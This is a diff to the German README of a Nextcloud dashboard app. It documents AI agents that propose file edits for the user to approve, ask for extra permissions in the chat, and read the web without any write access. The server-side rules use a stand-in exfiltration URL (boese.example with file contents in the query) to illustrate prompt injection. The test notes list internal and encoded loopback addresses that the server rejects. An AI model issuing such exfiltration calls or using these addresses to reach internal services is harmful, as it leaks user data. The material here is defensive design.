@@ -4,7 +4,8 @@
 icons that behave like apps on an iPhone (wiggle mode, folders, zoom when opening). Apps from the Nextcloud app store
 can be installed from the page, but only those the administrator has approved. An AI chat in the header talks to the
 assistant and to agents: ready-made ones from the administrator and the users' own, which always work with the
-permissions of the person talking to them. Texts in German, English, Spanish and French. Licence: AGPL-3.0.*
+permissions of the person talking to them; they can ask for more rights in the chat, propose changes to files and, if allowed,
+read public web pages. Texts in German, English, Spanish and French. Licence: AGPL-3.0.*
 
 Kleine Nextcloud-App für das **Dashboard**, im Stil von [somethingwithai.net](https://www.somethingwithai.net/):
 große, dünne Begrüßung, darunter in Graublau „Was kann … für dich tun?“, in der Mitte eine **Chat-Leiste zum
@@ -19,6 +20,7 @@ Außerdem bringt sie die Schrift **Quicksand** mit (OFL), die ein eigenes Theme 
 | `appinfo/routes.php`, `lib/Controller/LayoutController.php` | `POST /apps/heimstart/layout`: speichert je Konto die Einrichtung der Startseite (Nutzer-Einstellung `heimstart/layout`, JSON); die Standard-Schnittstelle der Nextcloud nimmt für fremde Apps nichts an (HTTP 400) |
 | `js/chat.js`, `css/chat.css`, `lib/Controller/ChatController.php`, `KopplungController.php` (Verbinden mit einem Befehl), `lib/Service/Kopplung.php`, `lib/Service/Chats.php`, `Assistent.php`, `Kontext.php`, `lib/BackgroundJob/Aufraeumen.php`, `lib/Migration/` | KI-Chat in der Kopfleiste: Fenster, Gespräche (Tabellen `hs_chats`, `hs_chat_nachr`), Anbindung an den Assistenten, offene Datei als Kontext, automatisches Löschen |
 | `js/agenteditor.js`, `css/agenteditor.css`, `lib/Controller/AgentenController.php`, `lib/Service/Agenten.php`, `Agentenlauf.php`, `Sprachmodell.php`, `Werkzeuge.php`, `Vorlagen.php`, `lib/Command/AgentenVorlagen.php` | Agenten im KI-Chat (seit 0.9.0): Formular und Symbol, Agenten speichern (Tabelle `hs_agenten`), Gesprächsschleife mit Werkzeugen, Anbindung an das Sprachmodell, Werkzeuge mit den Rechten des Kontos, Vorlagen |
+| `lib/Service/Anfragen.php`, `Aenderungen.php`, `Netz.php`, `Erklaerungen.php`, `js/erklaerung.js`, `daten/erklaerungen.json` | Seit 0.10.0: Anfragen im Gespräch (Tabelle `hs_anfragen`), Dateien ändern nach Bestätigung, Internet nur lesend (SearXNG), ?-Knöpfe mit Erklär-Fenster |
 | `lib/Controller/StoreController.php`, `lib/Service/Freigabe.php`, `lib/Service/Symbole.php` | Neue Apps laden: Liste der freigegebenen Apps, Installieren (nur freigegebene), Symbole aus dem Release-Archiv, Freigaben pflegen (nur Administrator) |
 | `lib/Settings/`, `templates/verwaltung.php`, `js/verwaltung.js`, `css/verwaltung.css` | Verwaltungsseite „Heimstart“: der Administrator gibt Apps aus dem App-Store zum Laden frei, verbindet den Assistenten und das Sprachmodell, pflegt vorgefertigte Agenten |
 | `js/kichat.js`, `css/kichat.css` | Chat-Leiste: Fenster in das Talk-Einzelgespräch mit dem Konto des Assistenten. Erscheint nur, wenn es das Gespräch gibt |
@@ -202,6 +204,70 @@ occ config:app:set heimstart tika_url --value http://tika:9998         # optiona
 
 `theme.sh` macht das bei den Mandanten (`LITELLM_URL`, `LITELLM_KEY`, Tika aus dem Stack) und in der Familien-Cloud (Key aus `ki-key`, LiteLLM auf lightmeup)
 von selbst. Das Fenster erscheint, sobald der Assistent **oder** das Sprachmodell eingetragen ist. Wird ein Konto gelöscht, verschwinden seine eigenen Agenten.
+
+## Agenten: Schritt für Schritt, Anfragen, Internet (seit 0.10.0, 18.12.2026)
+
+Wünsche von Matthias am 18.12.2026, offene Fragen nach seinem Auftrag selbst entschieden (Begründungen in
+[Entscheidung S6](../../../docs/saas_aufbau/entscheidungen.md)).
+
+**Neuer Agent in vier Schritten.** „Eigenen Agenten erstellen“ führt durch *Aussehen* (Symbol, Farbe, Name), *Aufgabe* (Kurzbeschreibung und Anweisung,
+mit drei Beispielen zum Antippen und dem Knopf „Entwurf schreiben lassen“: Das Sprachmodell schreibt aus Name und Beschreibung eine Anweisung in der Sprache
+des Kontos), *Rechte* und *Teilen*; am Ende steht eine Zusammenfassung. Jeder Schritt prüft seine Felder, „Zurück“ verliert nichts. Bearbeiten zeigt alles
+auf einer Seite wie bisher.
+
+**Knopf in der Auswahl.** In „Mit wem möchtest du sprechen?“ erscheint beim Darüberfahren (und bei Tastatur-Fokus; auf Touch-Geräten immer) rechts ein Knopf:
+Stift bei eigenen Agenten (öffnet das Formular), Zahnrad für den Administrator bei vorgefertigten Agenten und beim Assistenten (springt auf die Verwaltungsseite,
+`#agent-<id>` öffnet dort gleich den richtigen Agenten), sonst ein „i“ mit einer Übersicht: was der Agent darf, Internet, von wem.
+
+**?-Knöpfe mit Erklär-Fenster.** Neben jedem Recht, bei Internet und Teilen steht ein „?“. Es öffnet ein kleines Fenster mit einem festen Text (sofort da,
+ohne Wartezeit) und drei Beispiel-Fragen; eigene Fragen beantwortet das Sprachmodell **nur aus diesen Texten** (bei Rechten wäre eine erfundene Antwort
+gefährlich), ohne Werkzeuge, nichts wird gespeichert, höchstens sechs Fragen je Fenster. Die Texte stehen in `daten/erklaerungen.json` (vier Sprachen).
+
+**Neues Recht „Dateien ändern“.** Ein Agent ändert nie selbst. Er schlägt eine Änderung vor; im Chat erscheint eine Karte mit vorher/nachher (rot/grün),
+die der Server aus der tatsächlichen Änderung baut, nicht aus der Beschreibung des Agenten. **Übernehmen** schreibt eine neue Version (Nextcloud behält die
+alte unter „Versionen“), **Rückgängig** stellt den alten Stand wieder her (7 Tage), **Verwerfen** lässt die Datei, wie sie ist. Hat jemand die Datei
+inzwischen geändert, gilt der Vorschlag als veraltet und wird nicht geschrieben.
+
+- Text (`.md`, `.txt`, `.csv`, `.json` …, bis 1 MB): ganzer neuer Inhalt oder Ersetzungen.
+- Word, Excel, PowerPoint und OpenDocument (bis 30 MB): nur **Ersetzungen im Text eines Absatzes** (Excel: einer Zelle). Der neue Text übernimmt das Format
+  der Stelle; Bilder, Tabellen und Formatvorlagen bleiben. Ganze Absätze hinzufügen oder löschen geht so nicht; dafür legt der Agent eine Kopie in „Von Agenten“ an.
+- Höchstens drei Vorschläge je Antwort; nur Dateien, die das Konto ändern darf.
+
+**Rechte im Gespräch anfragen.** Fehlt einem Agenten ein Recht für eine Bitte („Bearbeite dieses Dokument“), fragt er im Chat danach. Die Karte nennt das Recht
+und den Grund; bei eigenen Agenten: **Für dieses Gespräch**, **Immer** (ändert den Agenten) oder **Nein**; bei vorgefertigten nur **Für dieses Gespräch**
+oder **Nein**. Danach macht der Agent mit der Bitte weiter. Grenzen, die der Server prüft:
+
+- Anfragen kann ein Agent nur Rechte, die der Administrator eigenen Agenten erlaubt. Ein **geteilter** Agent kann nichts anfragen, was anlegt oder ändert.
+- Internet ist nur anfragbar, wenn eigene Agenten höchstens „das ganze Internet“ dürfen.
+- Offene Anfragen verfallen nach 24 Stunden; jede lässt sich nur einmal entscheiden (sonst HTTP 409), fremde Konten sehen sie nicht (404).
+
+**Internet nur lesend, drei Stufen.** *Kein Internet* (Vorgabe), *Nur bestimmte Seiten* (Liste von Domains, mit Unterdomains, höchstens 20) oder
+*Suchen und das ganze Internet lesen*. Gelesen wird nur: keine Formulare, kein POST, keine Anmeldung. Eine Stufe „darf auch schreiben“ gibt es bewusst nicht
+(ein Agent, der Dateien liest und ins Netz schreiben kann, könnte Daten hinaustragen). Feste Regeln, egal was in der Anweisung steht:
+
+- **Keine selbst gebauten Adressen:** Ein Agent öffnet nur Adressen aus dem Gespräch, aus Suchtreffern oder aus Links gelesener Seiten.
+  So kann eine präparierte Seite ihn nicht dazu bringen, `https://boese.example/?d=<Dateiinhalt>` aufzurufen.
+- **Nichts Internes:** nur http/https auf Port 80/443, jede aufgelöste IP muss öffentlich sein (kein Heimnetz, Docker-Netz, Router, `localhost` in allen
+  Schreibweisen). Die geprüfte IP wird für die Verbindung festgehalten, jede Weiterleitung wird neu geprüft.
+- Höchstens 2 MB und 15 s je Seite, Text auf 15.000 Zeichen gekürzt; Links in der Antwort, die nicht aus dem Gespräch stammen, entfernt der Server.
+- Suchen braucht SearXNG mit JSON-Ausgabe (App-Einstellung `suche_url`, bei Mandanten und Familien-Cloud der Container `searxng`, nur im Stack-Netz).
+- Der Administrator legt fest, wie weit **eigene** Agenten höchstens dürfen (`agenten_internet`: `aus`, `liste`, `alle`; Vorgabe `aus`);
+  vorgefertigte Agenten stellt er einzeln ein.
+
+**Vier Sprachen überall.** Alle neuen Texte gibt es auf Deutsch, Englisch, Französisch und Spanisch. `node tools/heimstart_texte_pruefen.mjs` prüft, dass
+jede Tabelle in jeder Sprache dieselben Schlüssel hat, jeder feste Aufruf einen Schlüssel findet und jedes Recht eine Erklärung hat.
+
+**Gemessen** (probe, 18.12.2026, `qwen4-35b-a3b`, Testmandant mit erfundenen Daten, je ein Lauf): Agent ohne Recht fragt danach 6,2 s; nach „Für dieses
+Gespräch“ Vorschlag mit vorher/nachher 5,3 s; Antwort im Erklär-Fenster 3,9 s; Entwurf einer Anweisung 4,7 bis 5,9 s (de, fr, es); Seite von
+de.wikipedia.org lesen (Stufe Liste) 8,3 s; Suche mit SearXNG und Quellen (Stufe alle) 42,3 s. Geprüft: Word-Ersetzung behält fett und kursiv,
+Excel-Ersetzung über mehrere Textstücke einer Zelle behält fett; veraltete Vorschläge werden nicht geschrieben; `10.17.12.23`, `localhost`, `localtest.me`,
+`[::1]`, `2130706433`, `0x7f000001`, `nextcloud` und `caddy` werden abgelehnt. Nicht direkt gemessen: Weiterleitung von einer öffentlichen auf eine interne
+Adresse (die Testdienste httpbin und httpbingo antworteten mit 403); sie läuft durch dieselbe Prüfung wie jeder direkte Aufruf (Rechnung).
+
+```bash
+occ config:app:set heimstart suche_url --value http://searxng:8080      # theme.sh setzt das, wenn der Stack searxng hat
+occ config:app:set heimstart agenten_internet --value liste             # aus | liste | alle (für eigene Agenten)
+```
 
 ## Weitere Änderungen in 0.8.0
 
